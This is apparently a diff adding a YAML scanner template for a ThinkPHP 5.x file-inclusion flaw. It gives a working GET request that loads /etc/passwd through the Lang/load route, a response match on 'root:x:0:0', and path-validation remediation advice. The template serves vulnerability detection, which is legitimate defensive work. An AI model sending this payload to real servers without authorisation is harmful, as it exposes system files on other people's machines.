@@ -1,0 +1,59 @@
+Id:
+VulnIde: 'vuln-Tss-1162-2'
+Name: 'thinkphp 5.x版本存在文件包含漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/?s=index/\think\Lang/load&file=/etc/passwd'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: 'root:x:0:0'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】一、漏洞简介
+
+  ThinkPHP，是为了简化企业级应用开发和敏捷WEB应用开发而诞生的开源轻量级PHP框架。thinkphp 5.x版本存在文件包含漏洞
+
+  二、影响版本
+
+  ThinkPHP 5.x
+
+  三、资产测绘
+
+  特征
+
+
+
+
+
+  四、漏洞复现
+
+
+  GET /?s=index/\think\Lang/load&file=/etc/passwd HTTP/1.1
+  Host: 
+  User-Agent: Java/1.8.0_291
+  Accept: text/html, image/gif, image/jpeg, *; q=.2, */*; q=.2
+  【判定依据】响应体出现 `root:x:0:0`（Linux /etc/passwd 首行）——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-65682）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
